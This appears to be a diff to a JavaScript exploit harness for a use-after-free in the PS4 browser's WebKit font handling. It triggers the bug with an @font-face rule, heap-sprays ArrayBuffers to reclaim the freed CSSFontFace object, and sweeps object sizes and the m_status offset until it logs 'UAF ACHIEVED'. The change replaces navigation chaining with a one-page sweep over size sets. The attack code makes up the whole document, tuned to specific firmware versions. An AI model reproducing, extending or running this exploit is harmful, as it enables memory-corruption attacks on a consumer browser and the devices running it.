@@ -77,11 +77,20 @@
     return isNaN(n) ? fallback : n;
   }
 
-  var SPRAY_COUNT = intArg("spray", 0xb0);
+  var SPRAY_COUNT = intArg("spray", 0x20);
   var UAF_RULE =
     "@font-face { font-family: b; src: url(nonexistent-font.woff); unicode-range: U+0042; }";
 
-  var DEFAULT_SIZES = [0xb8, 0xc0, 0xa8, 0xb0, 0xc8, 0xd0, 0xe0, 0x120, 0x128];
+  /* fastMalloc rounds to 16-byte classes, so a struct of 0xbc is reached by an
+     ArrayBuffer of either 0xb8 or 0xc0. step 8 across a narrow band is enough.
+     CSSFontFace was 0x128 at 6.00 and 0xb8 from 9.00 on, so the band starts
+     below 0xb8 and walks up. */
+  var SETS = {
+    1: [0x90, 0x98, 0xa0, 0xa8, 0xb0, 0xb8, 0xc0, 0xc8, 0xd0],
+    2: [0xd8, 0xe0, 0xe8, 0xf0, 0xf8, 0x100, 0x108, 0x110, 0x118],
+    3: [0x120, 0x130, 0x140, 0x150, 0x160, 0x180, 0x1a0, 0x200, 0x280]
+  };
+  var DEFAULT_SIZES = SETS[1];
   var STATUSES = [0x7a, 0x78, 0x80, 0x70, 0x60, 0xa8, 0x120];
   var FAMILIES = ["Helvetica", "Arial", "Sans Serif", "sans-serif", "Times New Roman"];
 
@@ -392,21 +401,12 @@
     }
   }
 
-  /* one attempt per document, then navigate. the document teardown is the
-     reset, because an unsettled fonts.load cannot be cancelled. */
-  async function runChain() {
-    var sizes = makeSizes();
+  /* one page, a short list, no navigation. the PS4 browser does not hand
+     memory back on navigation the way a desktop browser does, so the sweep
+     stays small and the spray stays small. */
+  async function runSweep(sizes) {
     var status = hexArg("status", 0x7a);
-    var timeoutMs = intArg("stimeout", 2000);
-    var totalMs = intArg("timeout", 2500);
-    var idx = intArg("i", 0);
-
-    try { localStorage.setItem(STORE_NEXT, String(idx)); } catch (e) { /* blocked */ }
-
-    if (idx >= sizes.length) {
-      finish();
-      return;
-    }
+    var timeoutMs = intArg("stimeout", 700);
 
     var caps = stage0();
     var broken = false;
@@ -415,100 +415,86 @@
       if (caps[i][0] === "insertRule" && String(caps[i][1]).indexOf("ok") !== 0) broken = true;
     }
     log("");
-    log("=== chain " + (idx + 1) + "/" + sizes.length + " ===");
+    if (broken) {
+      log("stylesheet is unusable in this document, stopping.");
+      say("stylesheet broken", "bad");
+      return;
+    }
 
-    var picked = await resolveFamily(totalMs);
-    if (picked === null) {
+    var fam = await resolveFamily(timeoutMs);
+    if (fam === null) {
       log("  -> no local family resolved.");
       say("no local font", "bad");
       return;
     }
-    log("  -> " + picked + " | testing sizeof=0x" + sizes[idx].toString(16));
+    log("  -> " + fam);
     log("");
+    log("=== sweep: " + sizes.length + " sizes, spray=" + SPRAY_COUNT +
+      ", status=0x" + status.toString(16) + ", timeout=" + timeoutMs + "ms ===");
 
-    var r = await attempt(sizes[idx], status, timeoutMs, picked);
-    ALL.push(r);
-    saveRun(r);
-    log(oneLine(r));
-
-    var done = isWin(r) || r.reclaimed.length > 0;
-    if (done) {
-      try { localStorage.setItem(STORE_NEXT, "win"); } catch (e) { /* blocked */ }
-      log("");
-      if (isWin(r)) {
-        log("=== UAF ACHIEVED ON THIS BUILD ===");
-        log("  sizeof   = 0x" + r.sizeOf.toString(16));
-        log("  m_status = 0x" + r.statusOff.toString(16));
-        say("UAF ACHIEVED", "ok");
-      } else {
-        log("=== reclaim at sizeof=0x" + r.sizeOf.toString(16) + " ===");
-        log("  now sweep m_status at this size: ?size=0x" + r.sizeOf.toString(16) +
-          "&status=<candidate>&auto=1");
-        say("size 0x" + r.sizeOf.toString(16), "ok");
+    var hit = null;
+    for (var s = 0; s < sizes.length; s++) {
+      var r = await attempt(sizes[s], status, timeoutMs, fam);
+      ALL.push(r);
+      saveRun(r);
+      log("  " + oneLine(r));
+      if (r.reclaimed.length > 0) {
+        hit = r;
+        log("    ^ reclaim");
+        break;
       }
+    }
+
+    if (hit === null) {
+      log("");
+      log("=== no reclaim in this set ===");
+      say("no reclaim in this set", "bad");
       return;
     }
 
-    var nextParams = baseParams();
-    nextParams.push(["chain", "1"]);
-    nextParams.push(["i", String(idx + 1)]);
-    nextParams.push(["status", "0x" + status.toString(16)]);
-    if (!broken) {
-      log("  next in 400ms...");
-      setTimeout(function () {
-        location.replace(urlFor(nextParams));
-      }, 400);
+    log("");
+    log("=== size pinned at 0x" + hit.sizeOf.toString(16) + ", sweeping m_status ===");
+    var win = null;
+    for (var st = 0; st < STATUSES.length; st++) {
+      var r2 = await attempt(hit.sizeOf, STATUSES[st], Math.max(timeoutMs, 1500), fam);
+      ALL.push(r2);
+      saveRun(r2);
+      log("  " + oneLine(r2));
+      if (isWin(r2)) {
+        win = r2;
+        break;
+      }
+    }
+
+    log("");
+    if (win !== null) {
+      log("=== UAF ACHIEVED ON THIS BUILD ===");
+      log("  sizeof   = 0x" + win.sizeOf.toString(16));
+      log("  m_status = 0x" + win.statusOff.toString(16));
+      say("UAF ACHIEVED", "ok");
     } else {
-      log("  stylesheet is not usable in this document, stopping.");
-      say("stylesheet broken", "bad");
+      log("=== size 0x" + hit.sizeOf.toString(16) + " reclaims, status not found ===");
+      log("    next: ?size=0x" + hit.sizeOf.toString(16) + "&status=<candidate>&auto=1");
+      say("size 0x" + hit.sizeOf.toString(16), "run");
     }
   }
 
   function finish() {
     var map = readRuns();
-    var sizes = makeSizes();
-    var rows = [];
-    var hit = null;
-    for (var i = 0; i < sizes.length; i++) {
-      var key = "0x" + sizes[i].toString(16);
-      if (!map[key]) {
-        rows.push(key + "  not tried");
-        continue;
-      }
-      rows.push(oneLine(map[key]));
-      if (map[key].reclaimed.length > 0) {
-        hit = map[key];
-      }
+    var keys = Object.keys(map);
+    log("=== stored runs: " + keys.length + " ===");
+    for (var i = 0; i < keys.length; i++) {
+      log("  " + oneLine(map[keys[i]]));
     }
-    log("=== sweep finished ===");
-    for (var j = 0; j < rows.length; j++) log("  " + rows[j]);
-    if (resultsEl) resultsEl.textContent = rows.join("\n");
-    if (hit) {
-      say("reclaim at 0x" + hit.sizeOf.toString(16), "ok");
-    } else {
-      say("no reclaim anywhere", "bad");
+    if (resultsEl) {
+      resultsEl.textContent = keys.map(function (k) { return oneLine(map[k]); }).join("\n");
     }
-    try { localStorage.setItem(STORE_NEXT, "done"); } catch (e) { /* blocked */ }
+    say(keys.length + " runs stored", "");
   }
 
   function boot() {
     var mode = Q.get("mode");
-
-    /* one short link does the whole thing: ?go=1 picks the wide range and the
-       sweep timeout, then the chain drives itself by navigation. */
-    if (Q.get("go") === "1") {
-      if (!Q.get("wide") && !Q.get("from")) {
-        Q.set("wide", "1");
-        Q.set("from", "0x80");
-        Q.set("to", "0x180");
-        Q.set("step", "0x8");
-      }
-      if (!Q.get("stimeout")) Q.set("stimeout", "1200");
-      Q.set("chain", "1");
-      Q.set("auto", "1");
-    }
-
-    var chain = Q.get("chain") === "1";
+    var go = Q.get("go");
 
     if (Q.get("report") === "1" || mode === "report") {
       say("report", "");
@@ -516,16 +502,16 @@
       return;
     }
 
-    if (chain) {
-      say("chaining", "run");
-      runChain();
+    if (go !== null && Object.prototype.hasOwnProperty.call(SETS, go)) {
+      say("sweeping", "run");
+      runSweep(SETS[go]);
       return;
     }
 
     if (Q.get("auto") === "1") {
       say("running", "run");
-      if (mode === "chain") {
-        runChain();
+      if (mode === "sweep") {
+        runSweep(makeSizes());
       } else {
         runSingle();
       }
@@ -533,7 +519,7 @@
     }
 
     say("idle", "");
-    log("press run for a single attempt, or use a link above.");
+    log("press a start button, or use a link above.");
   }
 
   window.uaf1404 = {
